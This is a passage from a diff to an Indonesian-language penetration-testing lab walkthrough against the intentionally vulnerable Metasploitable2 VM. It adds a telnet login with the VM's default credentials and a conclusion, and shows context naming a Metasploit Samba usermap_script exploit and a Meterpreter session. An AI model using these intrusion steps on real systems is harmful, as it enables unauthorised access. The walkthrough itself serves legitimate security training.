@@ -102,6 +102,51 @@ _[*] Auxiliary module execution completed_
 
 ***
 
+### Exploitasi Port 23 - TELNET
+
+_telnet 192.168.100.39_
+
+_Trying 192.168.100.39..._
+
+_Connected to 192.168.100.39._
+
+_Escape character is '^]'._
+
+_Warning: Never expose this VM to an untrusted network!_
+
+_Contact: msfdev[at]metasploit.com_
+
+_Login with msfadmin/msfadmin to get started_
+
+
+_metasploitable login: msfadmin_
+
+_Password:_
+
+_Last login: Sun Sep  8 09:35:57 EDT 2024 from 192.168.100.36 on pts/1_
+
+_Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686_
+
+_The programs included with the Ubuntu system are free software;_
+
+_the exact distribution terms for each program are described in the_
+
+_individual files in /usr/share/doc/*/copyright._
+
+_Ubuntu comes with ABSOLUTELY NO WARRANTY, to the extent permitted by_
+_applicable law._
+
+_To access official Ubuntu documentation, please visit:_
+_http://help.ubuntu.com/_
+
+_No mail._
+
+_msfadmin@metasploitable:~$ whoami_
+
+_msfadmin_
+
+***
+
 ### Exploitasi Port 139 & 445 - SAMBA 
 
 **Menggunakan exploit dari metasploit exploit/multi/samba/usermap_script**
@@ -256,3 +301,9 @@ _[*] Sending stage (58829 bytes) to 192.168.100.39_
 _[*] Meterpreter session 8 opened (192.168.100.36:4444 -> 192.168.100.39:56937) at 2024-09-06 14:37:49 +0000_
 
 _(Meterpreter 8)(/) >_
+
+
+***
+
+### Conclusion
+Selamat, Anda telah berhasil memperoleh akses root ke mesin Metasploitable2 melalui berbagai teknik eksploitasi port. Panduan ini berfungsi sebagai panduan komprehensif untuk tujuan edukasi, yang menunjukkan pentingnya mengamankan sistem terhadap potensi kerentanan.
